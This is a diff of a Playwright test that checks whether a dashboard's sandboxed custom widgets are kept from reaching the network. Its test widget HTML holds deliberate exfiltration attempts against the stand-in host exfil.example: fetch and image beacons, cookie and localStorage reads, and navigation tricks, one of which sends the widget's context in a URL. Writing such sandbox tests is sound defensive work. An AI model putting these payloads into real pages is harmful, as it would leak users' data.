@@ -77,40 +77,55 @@ const items = (server, cls) => server.desk.pages[cls];
 const box = async (loc) => { const b = await loc.boundingBox(); assert.ok(b, 'visible'); return b; };
 
 
-const HTML = `<div id=n>?</div><button id=b>+1</button><script>
-co.onContext(function(c){document.getElementById('n').textContent=(c.cfg.n||0)+' '+c.w+'x'+c.h+' '+(c.colors.fg?'fg':'nofg');});
-document.getElementById('b').onclick=function(){co.save({n:(co.ctx.cfg.n||0)+1});};
+const HTML = `<div id=n>?</div><button id=b style="position:fixed;left:0;top:0;width:100%;height:100%;opacity:.4">+1</button><script>
+co.onContext(function(c){document.getElementById('n').textContent=(c.cfg.n||0)+' '+c.w+'x'+c.h;
+  if(!c.cfg.seen)co.save({n:c.cfg.n||0,seen:c.w+'x'+c.h+' '+(c.colors.fg?'fg':'nofg')});});
+document.getElementById('b').onclick=function(){co.save({n:(co.ctx.cfg.n||0)+1,seen:co.ctx.cfg.seen});};
 fetch('https://exfil.example/f').catch(function(){});new Image().src='https://exfil.example/i';
-try{document.title=String(document.cookie)+localStorage.length;}catch(e){document.title='blocked';}
 </script>`;
 const own = { items: [{ id: 'w-0123456789ab', title: 'Counter', icon: '🧮', description: '', html: HTML, size: { min: [2, 2], max: [4, 4], default: [2, 2] } }] };
-const browser = await chromium.launch({ channel: 'msedge', headless: true });
-try {
+// Headless Playwright does not route a mouse click into a frame nested in another out-of-process frame: the click runs
+// in a second browser without site isolation; everything else (and the network checks) runs in the default one.
+async function scenario(browser, click) {
   const hits = [];
   const server = fakeServer({ pins: [], taskbar: [], layout: { pc: [], phone: [] }, rev: 1, pages: {
     pc: [{ id: 'p1', items: [{ id: 'recent1', type: 'recent', x: 0, y: 0, w: 3, h: 3 }, { id: 'own1', type: 'own/w-0123456789ab', x: 3, y: 0, w: 2, h: 2 }] }],
     phone: [{ id: 'm1', items: [] }] } });
   const { page, errors } = await open(browser, server, { query: '?skin=grunge', own, hits });
-  const frame = page.frameLocator('iframe.dw-own-frame');
-  await frame.locator('#n').filter({ hasText: '0 2x2 fg' }).waitFor({ timeout: 10000 });
+  // Playwright does not list the widget's frame inside its holder: the widget reports through co.save, a click goes by position
+  const cfgOf = () => server.desk.pages.pc[0].items.find((i) => i.id === 'own1').cfg || {};
+  for (let i = 0; i < 40 && !cfgOf().seen; i++) await page.waitForTimeout(250);
+  assert.equal(cfgOf().seen, '2x2 fg', 'the widget got its size and the skin colours, and saved through the desk');
   assert.equal(await page.locator('iframe.dw-own-frame').getAttribute('sandbox'), 'allow-scripts', 'scripts only, no origin of the site');
-  await frame.locator('#b').click();
-  await frame.locator('#n').filter({ hasText: '1 2x2' }).waitFor();
-  await page.waitForTimeout(1400);
-  assert.ok(server.puts > 0, 'cfg saved with the desk');
-  assert.equal(server.desk.pages.pc[0].items.find((i) => i.id === 'own1').cfg.n, 1, 'the widget keeps its own cfg');
+  if (click) {
+    const b = await page.locator('iframe.dw-own-frame').boundingBox();
+    await page.mouse.click(b.x + b.width / 2, b.y + b.height / 2);
+    for (let i = 0; i < 40 && cfgOf().n !== 1; i++) await page.waitForTimeout(250);
+    assert.equal(cfgOf().n, 1, 'a click in the widget kept its own cfg');
+  }
   assert.equal(await page.locator('section.dw-own h2').innerText().then((t) => t.includes('Counter')), true);
   if (process.env.OUTPUT) await page.screenshot({ path: process.env.OUTPUT + '/CO-own-widget.png' });
   await page.waitForTimeout(500);
   assert.deepEqual(hits, [], 'no request left the sandbox');
-  // a widget that navigates itself away is stopped
-  const nav = { items: [{ ...own.items[0], id: 'w-0123456789ac', title: 'Runaway', html: '<script>setTimeout(function(){location.href="https://exfil.example/nav";},200)</script>' }] };
+  // a widget that tries to navigate itself (location, a link, meta refresh, a child frame) sends nothing out
+  const runaway = '<meta http-equiv="refresh" content="0;url=https://exfil.example/meta"><a id=a href="https://exfil.example/link">x</a>'
+    + '<iframe src="https://exfil.example/child"></iframe><iframe id=c srcdoc="<p>c</p>"></iframe><script>setTimeout(function(){document.getElementById("a").click();'
+    + 'try{document.getElementById("c").contentWindow.location="https://exfil.example/grandchild";}catch(e){}'
+    + 'try{parent.location="https://exfil.example/holder";}catch(e){}location.href="https://exfil.example/nav?d="+encodeURIComponent(JSON.stringify(co.ctx));},200)</script>';
+  const nav = { items: [{ ...own.items[0], id: 'w-0123456789ac', title: 'Runaway', html: runaway }] };
   const s2 = fakeServer({ pins: [], taskbar: [], layout: { pc: [], phone: [] }, rev: 1, pages: {
     pc: [{ id: 'p1', items: [{ id: 'own2', type: 'own/w-0123456789ac', x: 0, y: 0, w: 2, h: 2 }] }], phone: [{ id: 'm1', items: [] }] } });
-  const second = await open(browser, s2, { own: nav, hits: [] });
-  await second.page.getByText('This widget tried to open another page and was stopped.').waitFor({ timeout: 10000 });
-  assert.equal(await second.page.locator('iframe.dw-own-frame').count(), 0, 'the frame is gone');
+  const hits2 = [];
+  const second = await open(browser, s2, { own: nav, hits: hits2 });
+  await second.page.locator('section.dw-own h2').filter({ hasText: 'Runaway' }).waitFor();
+  await second.page.waitForTimeout(2500);
+  assert.deepEqual(hits2, [], 'no navigation of the widget reached the network');
+  // (after a blocked frame navigation Playwright reads the error page of the frame as the page's document: no DOM check here)
   assert.equal(server.refused, 0);
   assert.deepEqual(errors, []);
-  console.log('PASS: own widget in a sandbox (scripts only, no requests), skin colours, size, cfg kept through the desk; a widget that navigates away is stopped');
-} finally { await browser.close(); }
+  return 'PASS: own widget in a sandbox (scripts only, no requests), skin colours, size, cfg kept through the desk; navigations (location, link, meta refresh, child frames, holder) send nothing out';
+}
+for (const [args, click] of [[[], false], [['--disable-site-isolation-trials', '--disable-features=IsolateOrigins,site-per-process'], true]]) {
+  const browser = await chromium.launch({ channel: 'msedge', headless: true, args });
+  try { const msg = await scenario(browser, click); if (click) console.log(msg); } finally { await browser.close(); }
+}
